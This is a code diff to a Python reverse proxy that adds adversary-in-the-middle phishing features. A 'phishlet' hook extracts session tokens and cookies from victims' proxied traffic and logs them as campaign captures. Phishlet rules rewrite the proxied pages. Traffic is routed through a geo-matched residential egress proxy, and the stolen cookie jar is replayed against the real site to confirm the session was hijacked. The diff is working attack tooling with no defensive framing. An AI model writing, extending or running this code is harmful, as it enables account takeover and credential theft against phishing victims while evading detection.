@@ -61,6 +61,8 @@ class ProxyConfig:
     host_map: dict[str, str] = field(default_factory=dict)
     trust_proxy: bool = False           # honour X-Forwarded-For (Caddy front)
     behind_proxy: bool = False          # Caddy/nginx terminates LE TLS in front
+    phishlet: Any = None                # aitm.phishlets.Phishlet (sub-filters + extractors)
+    egress_proxy: str = ""              # geo-matched residential proxy URL (CONNECT tunnel)
 
 
 @dataclass
@@ -358,6 +360,24 @@ class Proxy:
             return
         self._capture_set_cookies(jar_key, raw_headers, path)
 
+        if self.cfg.phishlet is not None:
+            set_cookie_text = "\n".join(v for k, v in raw_headers if k.lower() == "set-cookie")
+            extracted = self.cfg.phishlet.extract(
+                body=rbody, set_cookie_text=set_cookie_text,
+                cookie_text=headers.get("cookie", ""), up_host=ctx.up_host)
+            if extracted:
+                with self.lock:
+                    jar = self.jars.setdefault(jar_key, {})
+                    jar.update(extracted)
+                log().info("aitm", "phishlet tokens extracted", ip=jar_key,
+                           names=list(extracted), path=path)
+                if self._campaign_id():
+                    is_token = bool(__import__("re").fullmatch(r"[a-z0-9]{8,}", jar_key or ""))
+                    self.store.add_capture(
+                        self._campaign_id(), "aitm_token_extract",
+                        {"path": path, "tokens": extracted, "jar": jar_key},
+                        token_=jar_key if is_token else "", ip=jar_key)
+
         no_body = method.upper() == "HEAD" or status in (204, 304)
         upstream_length = next((v for k, v in rheaders if k.lower() == "content-length"), None)
         if not no_body:
@@ -394,9 +414,48 @@ class Proxy:
         except OSError:
             pass
 
+    def _egress_parts(self) -> tuple[str, int, dict[str, str]] | None:
+        """(proxy_host, proxy_port, auth_headers) from cfg.egress_proxy, or None."""
+        raw = (self.cfg.egress_proxy or "").strip()
+        if not raw:
+            return None
+        u = urllib.parse.urlsplit(raw if "://" in raw else f"http://{raw}")
+        if not u.hostname:
+            return None
+        port = u.port or (443 if u.scheme == "https" else 80)
+        headers: dict[str, str] = {}
+        if u.username:
+            import base64 as _b64
+
+            cred = f"{urllib.parse.unquote(u.username)}:{urllib.parse.unquote(u.password or '')}"
+            headers["Proxy-Authorization"] = "Basic " + _b64.b64encode(cred.encode()).decode()
+        return u.hostname, port, headers
+
     def _forward(self, method: str, path: str, headers: dict[str, str],
                  body: bytes, ctx: _UpCtx | None = None) -> tuple[int, list[tuple[str, str]], bytes, list[tuple[str, str]]]:
         ctx = ctx or self._default_ctx
+        egress = self._egress_parts()
+        if egress:
+            proxy_host, proxy_port, proxy_auth = egress
+            cls = http.client.HTTPSConnection if ctx.up_scheme == "https" else http.client.HTTPConnection
+            kwargs = {"timeout": 45, "host": proxy_host, "port": proxy_port}
+            if ctx.up_scheme == "https" and not self.cfg.upstream_verify:
+                kwargs["context"] = ssl._create_unverified_context()
+            conn = cls(**kwargs)
+            fwd_headers = dict(headers, **proxy_auth)
+            fwd_path = path
+            if ctx.up_scheme == "https":
+                conn.set_tunnel(ctx.up_host, ctx.up_port, headers=proxy_auth)
+            else:
+                fwd_path = ctx.up_origin + path
+            try:
+                conn.request(method, fwd_path, body=body or None, headers=fwd_headers)
+                resp = conn.getresponse()
+                data = resp.read()
+                raw = list(resp.getheaders())
+                return resp.status, raw, data, raw
+            finally:
+                conn.close()
         cls = http.client.HTTPSConnection if ctx.up_scheme == "https" else http.client.HTTPConnection
         kwargs = {"timeout": 45}
         if ctx.up_scheme == "https" and not self.cfg.upstream_verify:
@@ -423,11 +482,33 @@ class Proxy:
         if not self.cfg.upstream_verify:
             tctx.check_hostname = False
             tctx.verify_mode = ssl.CERT_NONE
-        up = tctx.wrap_socket(socket.create_connection((ctx.up_host, ctx.up_port), timeout=30),
-                              server_hostname=ctx.up_host)
+        egress = self._egress_parts()
+        if egress and ctx.up_scheme == "https":
+            proxy_host, proxy_port, proxy_auth = egress
+            raw_sock = socket.create_connection((proxy_host, proxy_port), timeout=30)
+            authority = f"{ctx.up_host}:{ctx.up_port}"
+            lines = [f"CONNECT {authority} HTTP/1.1\r\n", f"Host: {authority}\r\n"]
+            for k, v in proxy_auth.items():
+                lines.append(f"{k}: {v}\r\n")
+            lines.append("\r\n")
+            raw_sock.sendall("".join(lines).encode("latin-1"))
+            resp_head = b""
+            while b"\r\n\r\n" not in resp_head and len(resp_head) < 16384:
+                chunk = raw_sock.recv(4096)
+                if not chunk:
+                    break
+                resp_head += chunk
+            if b" 200" not in resp_head.split(b"\r\n", 1)[0]:
+                raw_sock.close()
+                raise ConnectionError(f"egress CONNECT failed: {resp_head[:120]!r}")
+            plain = raw_sock
+        else:
+            plain = socket.create_connection((ctx.up_host, ctx.up_port), timeout=30)
+        up = tctx.wrap_socket(plain, server_hostname=ctx.up_host) if ctx.up_scheme == "https" else plain
         fwd_headers = dict(headers)
         fwd_headers["host"] = ctx.up_netloc
-        req = [f"{method} {path} HTTP/1.1\r\n"]
+        req_path = f"{ctx.up_origin}{path}" if egress and ctx.up_scheme == "http" else path
+        req = [f"{method} {req_path} HTTP/1.1\r\n"]
         for k, v in fwd_headers.items():
             req.append(f"{k}: {v}\r\n")
         req.append("\r\n")
@@ -497,6 +578,7 @@ class Proxy:
 
     def _rewrite_body(self, body: bytes, headers: list[tuple[str, str]],
                       ctx: _UpCtx | None = None) -> bytes:
+        ctx = ctx or self._default_ctx
         ctype = next((v for k, v in headers if k.lower() == "content-type"), "").lower()
         encoding = next((v for k, v in headers if k.lower() == "content-encoding"), "").lower()
         if encoding and encoding != "identity":
@@ -519,6 +601,13 @@ class Proxy:
         for a, b in sorted(candidates.items(), key=lambda kv: -len(kv[0])):
             if a and a != b:
                 text = text.replace(a, b)
+        if self.cfg.phishlet is not None:
+            variables = {
+                "pub_origin": ctx.pub_origin, "pub_host": ctx.pub_host,
+                "up_origin": ctx.up_origin, "up_host": ctx.up_host,
+                "pub_origin_escaped": ctx.pub_origin.replace("/", "\\/"),
+            }
+            text = self.cfg.phishlet.apply_text(text, ctx.up_host, variables)
         return text.encode("utf-8")
 
     # ------------------------------------------------------------------ capture
@@ -612,7 +701,10 @@ class Proxy:
         if not jar:
             return {"ok": False, "reason": "no cookie jar for that key (token or source IP)"}
         target = url or self.cfg.upstream
+        from ..util import proxies_dict
+
         r = requests.get(target, cookies=jar, timeout=timeout, allow_redirects=True,
+                         proxies=proxies_dict(self.cfg.egress_proxy or ""),
                          headers={"User-Agent": "Mozilla/5.0"})
         # Judge by PATH only: the default upstream hostname itself contains
         # "login", so scanning the full URL could never report success.
